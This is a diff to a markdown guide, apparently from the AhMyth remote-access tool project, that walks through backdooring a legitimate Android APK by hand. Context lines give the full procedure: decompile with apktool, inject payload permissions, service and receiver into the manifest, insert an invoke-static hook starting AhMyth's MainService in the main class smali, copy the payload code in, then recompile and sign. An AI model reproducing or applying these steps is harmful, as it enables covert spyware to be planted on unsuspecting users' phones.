@@ -13,11 +13,9 @@ apktool d original.apk
 ```
 java -jar apktool.jar d original.apk
 ```
-<br></br>
 
 #
 02. Enter the decompiled application folder and open the *AndroidManifest.xml* file in an editor such as *Visual Studio Code* or *Sublime*.
-<br></br>
 
 #
 03. Copy the payload permissions from the *"Payload Permissions"* dropdown tab below, and inject them with the applications existing permissions, then save the file. Follow the dropdown *"Help"* tab to view an example if you get stuck.
@@ -53,7 +51,7 @@ java -jar apktool.jar d original.apk
 <uses-permission android:name="android.permission.INSTALL_PACKAGE"/>
 ```
 </details>
-
+<br></br>
 <details>
   <summary>ℹ️ Help</summary>
 
@@ -64,7 +62,6 @@ Picture here
 - Original Manifest After Injection
 Picture here
 </details>
-<br></br>
 
 #
 04. Copy the payload *Service* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it before the closing `</application>` tag, then save the file. Follow the dropdown *"Help"* example for further help.
@@ -96,7 +93,6 @@ If the manifest does not contain any existing services, then insert the payload 
 - After
 - [Picture Here]()
 </details>
-<br></br>
 
 #
 05. Copy the payload *Receiver* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it before the closing `</application>` tag, then save the file. Follow the dropdown *"Help"* example for further help.
@@ -140,11 +136,11 @@ If the manifest does not contain any existing receivers, then insert the payload
 - Option A. Search for the application's main application class. When searching for the *Main Application Class* you'll want to locate the `<application>` tag within in the manifest contents, when you located this tag you'll then want to look for the `android:name` attribute, this will contain the application's *Main Application Class* name as well as it's path. 
   - NOTE: If the `android:name` attribute in the `<application>` tag contains `"android.app.Application"` as it's class name and path, then skip this option and move on to option *B*.
 <br></br>
-#
+<br></br>
 - Option B. If *Option A* proves unsuitable, then you can search for the application's main launcher activity class. When searching for the main launcher activity class, look for the first occurrence of an `<activity>` tag that includes `<intent-filter>  </intent-filter>` tags with the attributes `android.intent.action.MAIN` and `android.intent.category.LAUNCHER` located between them, (These *intent-filters* indicate that the activity is the main entry point of the application), inside the `<activity>` tag, you'll want to search for the `android:name` attribute which holds the name and path of the main launcher activity class.
   - NOTE: If the `android:name` attribute within the `<activity>` tag contains `"android.app.Activity"` as its class name and path, then skip this option and proceed to option C, as this doesn't point to a physical file.
 <br></br>
-#
+<br></br>
 - Option C. If both *Options A and B* prove unsuitable, then you can search the activity aliases for the a hookable class. When doing this you'll want to locate an `<activity-alias>` tag, and then locate the `android:name` attribute within it, one of these will point to a physical file.
   - NOTE: Keep in mind that *Option C* may prove to be quite time consuming for some applications, specifically large ones like Social Media apps, because the main class name and path output you get from either one of the Options in *this* Step is further utilised in *Step 7* when we start locating the `*.smali` file the manifest class name and path we extracted points to, but unfortunately there is not much you can do about that, so if you end up on *Option C*, then continue to perform *Option C* with *Step 7* until you locate a physical `*.smali` file.
 <br></br>
@@ -167,7 +163,8 @@ If the manifest does not contain any existing receivers, then insert the payload
 <br></br>
 
 </details>
-<br></br>
+
+
 
 #
 07. After you have extracted the name of a suitable Main Class from the manifest, you'll want to go ahead and open *PowerShell* if you're on Windows, or the *Terminal* if you're on Linux or macOS, and paste the appropriate command in order to quickly locate the correct *"*.Smali"* file we need to inject our hook into, make sure to replace `path/to/original` with the path to the original APK you are backdooring, and `Class-Name-Here.smali` with the application's main class name you extracted from the manifest.
@@ -179,11 +176,9 @@ set-location "path/to/original"; gci -recurse -filter "Class-Name-Here.smali" -f
 ```bash
 cd path/to/original; find -name "Class-Name-Here.smali"
 ```
-<br></br>
 
 #
 08. Once you have located the application's main class Smali file, we can proceed to open the file in text editor.
-<br></br>
 
 #
 09. Now we need to insert our Payload Hook so we can allow our payload to start once the original application starts, click the dropdown *ℹ️ Help* tab to see how, MAKE SURE YOU READ THIS PART, MANUAL BINDING WITH AHMYTH HAS CHANGED MASSIVELY SINCE RELEASE OF *v1.0-BETA.4*.
@@ -207,15 +202,12 @@ invoke-static {}, Lahmyth/mine/king/AhMyth/MainService;->start()V
 <br></br>
 - ['Payload hook Inserted Before "return-void"' Picture Here]()
 </details>
-<br></br>
 
 #
 10. Head into the Decompiled APK folder of your AhMyth Payload and enter the `smali` directory.
-<br></br>
 
 #
 11. Copy the payload folders inside the `smali` directory, excluding the `android` and `androidx` folders, these will be copied over later on.
-<br></br>
 
 #
 12. Head back into the decompiled original application we're backdooring, and create a new *smali_classes(X)* directory (where *"(X)"* refers to the directory's respective numbering), click to the dropdown tab below to see more information about creating *smali_classes(X)* directories appropriately.
@@ -250,19 +242,15 @@ So in order to create our new payload directory, all we need to do is following 
 <br></br>
 
 </details>
-<br></br>
 
 #
 13. Paste the copied AhMyth payload folders into the newly created *smali_classes(X)* directory.
-<br></br>
 
 #
 14. Head back into the `smali` folder of your decompiled AhMyth Payload, and copy the `android` & `androidx` folders.
-<br></br>
 
 #
 15. Paste the copied `android` & `androidx` folders, into the `smali` folder of the Decompiled original application and replace files if prompted.
-<br></br>
 
 #
 16. Close everything and recompile the Backdoored application using *apktool*.
@@ -272,8 +260,6 @@ apktool b original -o Ahmyth.apk
 ```
 java -jar apktool.jar b original -o Ahmyth.apk
 ```
-<br></br>
 
 #
 17. Sign the Backdoored application using an APK signer such as [Uber APK Signer](https://GitHub.com/patrickfav/uber-apk-signer)
-<br></br>
